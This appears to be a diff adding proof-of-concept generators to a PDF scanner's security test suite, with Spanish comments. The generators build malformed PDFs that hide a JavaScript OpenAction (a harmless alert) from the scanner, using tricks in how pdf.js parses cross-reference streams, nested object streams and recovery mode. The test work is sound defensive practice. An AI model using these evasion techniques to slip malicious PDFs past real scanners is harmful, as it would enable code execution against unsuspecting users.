@@ -354,3 +354,166 @@ export const POCS: Array<{ name: string; build: () => Buffer }> = [
   { name: "lin-aa", build: () => buildLin({ catalogExtra: "/AA << /WC << /S /JavaScript /JS (app.alert(2)) >> >>" }) },
   { name: "lin-attach", build: buildAttach },
 ];
+
+// ── Ronda 5 (H-1, H-2): PoC de la re-auditoría de la ronda 4 ──────────────────────────────────────────────────────────
+// Generadores deterministas de los PDF del auditor (los desplazamientos se calculan a mano; el relleno `/Pad` del objeto se busca
+// hasta que el Deflate no lleve «obj» ni «stream», para que el escáner de la ronda 4 no lo rechace por casualidad). pdf.js 6.5.438
+// ejecuta el OpenAction `app.alert('D8-bypass')` de cada uno (`getJSActions()`), y el texto plano no lleva ningún nombre activo.
+
+const R5_JS = "app.alert('D8-bypass')";
+const R5_HEADER = "%PDF-1.7\n%\xe2\xe3\xcf\xd3\n";
+/** Deflate sin «obj» ni «stream»: ni cabeceras ni palabras clave que el escáner de la ronda 4 vea por azar. */
+const quietDeflate = (build: (pad: number) => Buffer, max = 2000): { data: Buffer; pad: number } => {
+  for (let pad = 0; pad < max; pad++) {
+    const d = build(pad);
+    if (!d.includes(L("obj")) && !d.includes(L("stream"))) return { data: d, pad };
+  }
+  throw new Error("quietDeflate: sin suerte");
+};
+const r5Objs = (pad: number): Array<[number, string]> => [
+  [3, `<< /Type /Catalog /Pages 4 0 R /OpenAction << /S /JavaScript /JS (${R5_JS}) >> /Pad ${pad} >>`],
+  [4, "<< /Type /Pages /Kids [5 0 R] /Count 1 >>"],
+  [5, "<< /Type /Page /Parent 4 0 R /MediaBox [0 0 300 200] >>"],
+];
+const r5Classic = (entries: Record<number, number>, size: number): string => {
+  let s = `xref\n0 ${size}\n`;
+  for (let i = 0; i < size; i++) s += entries[i] !== undefined ? `${String(entries[i]).padStart(10, "0")} 00000 n \n` : `0000000000 ${i === 0 ? 65535 : "00000"} f \n`;
+  return s;
+};
+
+/** Segundo número de la cabecera escondida: todas las formas que el lector de números de pdf.js lee como un entero. */
+export const HIDDEN_GENS = ["-0", "+0", "0.0", "0.", "0-", "-"] as const;
+
+/**
+ * H-1: el ObjStm Flate `2 <gen> obj` va DENTRO de los datos crudos de un flujo sin filtro (6). El lector llega a él por un flujo de
+ * referencias SIN `/Type /XRef` (objeto 1, el primero del cuerpo) que el escáner no sigue:
+ *  - `ff` / `nul`: tras `startxref` hay un salto de página o un NUL; pdf.js solo cuenta espacio, tab, CR y LF como blanco, lee NaN, parte
+ *    de 0 y toma el objeto 1 como xref;
+ *  - `lin`: el objeto 1 es también un diccionario /Linearized colocado tras 1100 bytes de comentario (el escáner solo lo busca en el
+ *    primer kilobyte; pdf.js lo analiza donde esté y, sin `endobj` en el primer kilobyte, parte de 0);
+ *  - `lf` (control): `startxref` con un salto de línea normal; el lector sigue la tabla clásica y no ve el ObjStm.
+ */
+export function buildHidden(mode: "ff" | "nul" | "lin" | "lf", gen = "-0"): Buffer {
+  const { data, pad } = quietDeflate((p) => z(objStmText(r5Objs(p)).text));
+  const os = objStmText(r5Objs(pad));
+  const hidden = `2 ${gen} obj\n<< /Type /ObjStm /N ${os.n} /First ${os.first} /Filter /FlateDecode /Length ${data.length} >>\nstream\n`;
+  const hiddenBuf = Buffer.concat([L(hidden), data, L("\nendstream\nendobj\n")]);
+  let len = 0;
+  for (let pass = 0; pass < 4; pass++) {
+    const o = new Out(R5_HEADER);
+    if (mode === "lin") o.push("%" + "A".repeat(1100) + "\n");
+    const linKeys = mode === "lin" ? `/Linearized 1 /L ${String(len).padStart(8, "0")} /H [1 1] /O 5 /E 1 /N 1 /T 1 ` : "";
+    const d1 = `1 0 obj\n<< ${linKeys}/W [1 4 2] /Index [2 4] /Size 6 /Root 3 0 R /Length 28 >>\nstream\n`;
+    o.off[1] = o.n;
+    const afterObj1 = o.n + L(d1).length + 28 + L("\nendstream\nendobj\n").length;
+    const s6 = `6 0 obj\n<< /Length ${hiddenBuf.length} >>\nstream\n`;
+    const zAt = afterObj1 + L(s6).length;
+    o.push(d1).push(Buffer.concat([row(1, zAt, 0), row(2, 2, 0), row(2, 2, 1), row(2, 2, 2)])).push("\nendstream\nendobj\n");
+    o.off[6] = o.n;
+    o.push(s6);
+    if (o.n !== zAt) throw new Error("zAt");
+    o.push(hiddenBuf).push("\nendstream\nendobj\n");
+    o.off[7] = o.n;
+    o.push("7 0 obj\n<< /Type /Catalog /Pages 8 0 R >>\nendobj\n");
+    o.off[8] = o.n;
+    o.push("8 0 obj\n<< /Type /Pages /Kids [9 0 R] /Count 1 >>\nendobj\n");
+    o.off[9] = o.n;
+    o.push("9 0 obj\n<< /Type /Page /Parent 8 0 R /MediaBox [0 0 300 200] >>\nendobj\n");
+    const xAt = o.n;
+    o.push(r5Classic({ 1: o.off[1]!, 6: o.off[6]!, 7: o.off[7]!, 8: o.off[8]!, 9: o.off[9]! }, 10));
+    const sep = mode === "ff" ? "\f" : mode === "nul" ? "\0" : "";
+    o.push(`trailer\n<< /Size 10 /Root 7 0 R >>\nstartxref\n${sep}${xAt}\n%%EOF\n`);
+    const b = o.buf();
+    if (mode !== "lin" || b.length === len) return b;
+    len = b.length;
+  }
+  throw new Error("/L no converge");
+}
+
+/**
+ * H-2: el Catalog activo vive en un ObjStm (7) que es a su vez un flujo Flate DENTRO del ObjStm 2 (pdf.js analiza flujos dentro de un
+ * flujo de objetos). La xref (flujo, startxref normal) lista el objeto 7 dos veces: primero comprimido en 2 (la fila que usa pdf.js,
+ * que se queda con la primera) y después como un ObjStm sin filtro inocuo que el escáner sí valida (guarda todas las filas).
+ */
+export function buildNested(): Buffer {
+  const { data: innerData, pad } = quietDeflate((p) => z(objStmText(r5Objs(p)).text));
+  const inner = objStmText(r5Objs(pad));
+  const innerObj = Buffer.concat([L(`<< /Type /ObjStm /N ${inner.n} /First ${inner.first} /Filter /FlateDecode /Length ${innerData.length} >>\nstream\n`), innerData, L("\nendstream")]);
+  const outerHead = L("7 0\n");
+  const outerData = quietDeflate((p) => z(Buffer.concat([outerHead, innerObj, L(`\n% ${p}\n`)]))).data;
+  const o = new Out(R5_HEADER);
+  o.off[2] = o.n;
+  o.push(`2 0 obj\n<< /Type /ObjStm /N 1 /First ${outerHead.length} /Filter /FlateDecode /Length ${outerData.length} >>\nstream\n`).push(outerData).push("\nendstream\nendobj\n");
+  const dec = objStmText([
+    [3, "<< /Type /Catalog /Pages 4 0 R >>"],
+    [4, "<< /Type /Pages /Kids [5 0 R] /Count 1 >>"],
+    [5, "<< /Type /Page /Parent 4 0 R /MediaBox [0 0 300 200] >>"],
+  ]);
+  o.off[7] = o.n;
+  o.push(`7 0 obj\n<< /Type /ObjStm /N 3 /First ${dec.first} /Length ${dec.text.length} >>\nstream\n${dec.text}\nendstream\nendobj\n`);
+  o.off[8] = o.n;
+  o.push("8 0 obj\n<< /Type /Pages /Kids [9 0 R] /Count 1 >>\nendobj\n");
+  o.off[9] = o.n;
+  o.push("9 0 obj\n<< /Type /Page /Parent 8 0 R /MediaBox [0 0 300 200] >>\nendobj\n");
+  o.off[10] = o.n;
+  const rows: Buffer[] = [];
+  for (let i = 0; i <= 10; i++) {
+    if (i === 0) rows.push(row(0, 0, 65535));
+    else if (i === 2) rows.push(row(1, o.off[2]!, 0));
+    else if (i === 3) rows.push(row(2, 7, 0));
+    else if (i === 4) rows.push(row(2, 7, 1));
+    else if (i === 5) rows.push(row(2, 7, 2));
+    else if (i === 7) rows.push(row(2, 2, 0));
+    else if (i === 8 || i === 9 || i === 10) rows.push(row(1, o.off[i]!, 0));
+    else rows.push(row(0, 0, 0));
+  }
+  rows.push(row(1, o.off[7]!, 0)); // la segunda fila del objeto 7 (el señuelo sin comprimir)
+  const xr = Buffer.concat(rows);
+  o.push(`10 0 obj\n<< /Type /XRef /Size 11 /Index [0 11 7 1] /W [1 4 2] /Root 3 0 R /Length ${xr.length} >>\nstream\n`).push(xr).push("\nendstream\nendobj\n");
+  o.push(`startxref\n${o.off[10]}\n%%EOF\n`);
+  return o.buf();
+}
+
+/**
+ * H-1 (recuperación): la xref de la cadena (objeto 10) lleva UNA fila de tipo 3; el escáner la ignoraba y pdf.js descarta la sección
+ * entera, no tiene trailer y reconstruye. En la reconstrucción cualquier objeto que mencione `/XRef` seguido de un byte menor que 64
+ * (aquí el 5, con `/Kind /XRef`, sin `/Type /XRef`) pasa a ser un flujo de referencias y su diccionario el trailer.
+ */
+export function buildRecovery(): Buffer {
+  const { data, pad } = quietDeflate((p) =>
+    z(
+      objStmText([
+        [3, `<< /Type /Catalog /Pages 4 0 R /OpenAction << /S /JavaScript /JS (${R5_JS}) >> /Pad ${p} >>`],
+        [4, "<< /Type /Pages /Kids [12 0 R] /Count 1 >>"],
+        [12, "<< /Type /Page /Parent 4 0 R /MediaBox [0 0 300 200] >>"],
+      ]).text,
+    ),
+  );
+  const real = objStmText([
+    [3, `<< /Type /Catalog /Pages 4 0 R /OpenAction << /S /JavaScript /JS (${R5_JS}) >> /Pad ${pad} >>`],
+    [4, "<< /Type /Pages /Kids [12 0 R] /Count 1 >>"],
+    [12, "<< /Type /Page /Parent 4 0 R /MediaBox [0 0 300 200] >>"],
+  ]);
+  const hiddenBuf = Buffer.concat([L(`2 -0 obj\n<< /Type /ObjStm /N 3 /First ${real.first} /Filter /FlateDecode /Length ${data.length} >>\nstream\n`), data, L("\nendstream\nendobj\n")]);
+  const o = new Out(R5_HEADER);
+  const s6 = `6 0 obj\n<< /Length ${hiddenBuf.length} >>\nstream\n`;
+  o.off[6] = o.n;
+  const zAt = o.n + L(s6).length;
+  o.push(s6).push(hiddenBuf).push("\nendstream\nendobj\n");
+  const r5 = Buffer.concat([row(1, zAt, 0), row(2, 2, 0), row(2, 2, 1), row(2, 2, 2)]);
+  o.off[5] = o.n;
+  o.push(`5 0 obj\n<< /Kind /XRef /W [1 4 2] /Index [2 3 12 1] /Size 13 /Root 3 0 R /Length ${r5.length} >>\nstream\n`).push(r5).push("\nendstream\nendobj\n");
+  o.off[7] = o.n;
+  o.push("7 0 obj\n<< /Type /Catalog /Pages 8 0 R >>\nendobj\n");
+  o.off[8] = o.n;
+  o.push("8 0 obj\n<< /Type /Pages /Kids [9 0 R] /Count 1 >>\nendobj\n");
+  o.off[9] = o.n;
+  o.push("9 0 obj\n<< /Type /Page /Parent 8 0 R /MediaBox [0 0 300 200] >>\nendobj\n");
+  o.off[10] = o.n;
+  const rows: Buffer[] = [row(3, 0, 0)]; // objeto 0 de tipo 3: el escáner lo ignoraba, pdf.js descarta la sección
+  for (let i = 1; i <= 10; i++) rows.push([5, 6, 7, 8, 9, 10].includes(i) ? row(1, o.off[i]!, 0) : row(0, 0, 0));
+  const xr = Buffer.concat(rows);
+  o.push(`10 0 obj\n<< /Type /XRef /Size 11 /W [1 4 2] /Root 7 0 R /Length ${xr.length} >>\nstream\n`).push(xr).push("\nendstream\nendobj\n");
+  o.push(`startxref\n${o.off[10]}\n%%EOF\n`);
+  return o.buf();
+}
